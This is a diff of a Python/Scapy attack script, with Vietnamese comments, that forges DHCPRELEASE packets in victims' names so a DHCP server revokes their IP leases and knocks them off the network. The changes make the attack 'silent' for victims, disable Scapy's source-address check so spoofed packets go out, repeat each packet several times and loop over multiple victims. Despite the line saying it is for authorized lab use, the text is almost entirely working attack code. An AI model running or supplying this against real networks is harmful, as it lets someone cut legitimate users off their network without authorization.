@@ -1,7 +1,11 @@
 #!/usr/bin/env python3
 """
-DHCP RELEASE Spoofing - Multi-victim version
+DHCP RELEASE Spoofing - Silent version
 For demo / educational use in authorized lab environments only.
+
+Mechanism: Attacker gửi gói DHCPRELEASE giả mạo từ IP/MAC của victim đến DHCP server,
+dẫn đến server thu hồi (release) IP thuê của victim. Victim không cần gõ lệnh gì -
+toàn bộ diễn ra ngầm sau lưng, tương đương với victim chạy: dhclient -r eth0
 
 Usage:
     sudo python3 dhcp_release_spoof.py
@@ -10,6 +14,15 @@ Then follow the prompts in the terminal.
 
 from scapy.all import *
 import random
+import time
+import os
+import sys
+
+
+def check_root():
+    if os.geteuid() != 0:
+        print("[!] Cần chạy với quyền root/sudo (ví dụ: sudo python3 dhcp_release_spoof.py)")
+        sys.exit(1)
 
 
 def input_interface():
@@ -86,28 +99,41 @@ def input_victims():
     return victims
 
 
-def send_release(iface, server_ip, victim_ip, victim_mac):
+def send_release(iface, server_ip, victim_ip, victim_mac, count=3, interval=0.5):
+    """
+    Gửi gói DHCPRELEASE giả mạo từ IP/MAC của victim đến DHCP server.
+    Tương đương với việc victim chạy: dhclient -r eth0 (nhưng attacker làm thay victim).
+    """
+    # BẮT BUỘC: tắt kiểm tra IP nguồn của Scapy, cho phép gửi gói từ IP spoofed
+    conf.checkIPaddr = False
+
     mac_bytes = bytes.fromhex(victim_mac.replace(":", ""))
-    xid = random.randint(1, 999999)
+    xid = random.randint(1, 0xFFFFFFFF)
 
     release = (
         Ether(dst="ff:ff:ff:ff:ff:ff", src=victim_mac) /
         IP(src=victim_ip, dst=server_ip) /
         UDP(sport=68, dport=67) /
-        BOOTP(chaddr=mac_bytes, ciaddr=victim_ip, xid=xid) /
+        BOOTP(op=1, chaddr=mac_bytes, ciaddr=victim_ip, xid=xid) /
         DHCP(options=[
             ("message-type", "release"),
             ("server_id", server_ip),
             "end"
         ])
     )
-    sendp(release, iface=iface, verbose=0)
+
+    for i in range(count):
+        sendp(release, iface=iface, verbose=0)
+        if i < count - 1:
+            time.sleep(interval)
 
 
 def main():
     print("=" * 60)
-    print(" DHCP RELEASE SPOOFING - Multi victim")
+    print(" DHCP RELEASE SPOOFING - Silent (victim không cần làm gì)")
     print("=" * 60)
+
+    check_root()
 
     iface = input_interface()
     server_ip = input_server_ip()
@@ -117,15 +143,23 @@ def main():
         print("\nNo victims provided. Exiting.")
         return
 
+    count = 3
+    interval = 0.5
+
     print(f"\n[*] Ready to send spoofed DHCPRELEASE packets on interface '{iface}'")
     print(f"[*] Target DHCP Server : {server_ip}")
-    print(f"[*] Number of victims  : {len(victims)}\n")
+    print(f"[*] Number of victims  : {len(victims)}")
+    print(f"[*] Packets per victim : {count} (interval {interval}s)\n")
 
     for i, (victim_ip, victim_mac) in enumerate(victims, start=1):
-        send_release(iface, server_ip, victim_ip, victim_mac)
-        print(f"[+] #{i} Sent spoofed RELEASE for IP {victim_ip} (MAC {victim_mac})")
+        try:
+            send_release(iface, server_ip, victim_ip, victim_mac, count=count, interval=interval)
+            print(f"[+] #{i} Sent spoofed RELEASE for IP {victim_ip} (MAC {victim_mac})")
+        except Exception as e:
+            print(f"[-] #{i} Failed to send RELEASE for {victim_ip}: {e}")
 
     print("\n[*] Done. Check the Address Leases on the DHCP server to verify.")
+    print("[*] Victim's IP should now be released (tương đương victim chạy: dhclient -r eth0)")
 
 
 if __name__ == "__main__":
